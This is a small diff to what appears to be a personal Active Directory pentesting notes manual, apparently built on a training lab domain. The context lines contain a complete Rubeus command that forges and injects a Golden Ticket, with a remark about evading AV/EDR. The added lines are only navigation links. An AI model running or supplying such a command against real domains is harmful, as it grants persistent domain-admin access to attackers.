@@ -32,3 +32,10 @@
 > > # Forge and inject a Golden Ticket using Rubeus (often bypasses basic AV/EDR better than Mimikatz)
 > > Rubeus.exe golden /user:FakeAdmin /domain:inlanefreight.local /sid:S-1-5-21-3842939050-3880317879-2865463114 /rc4:9d765b482771505cbe97411065964d5f /userid:500 /groups:512,519 /ptt
 > > ```
+
+---
+> [!INFO] 🗂️ Navigation
+> Section hub → [[🗂️ AD_HUB]]  ·  Manual home → [[README]]
+
+> [!NOTE] 🔗 Related
+> [[🏰 12_NTDS]] · [[🔄 20_DCSync]] · [[🥈 Silver Ticket]]
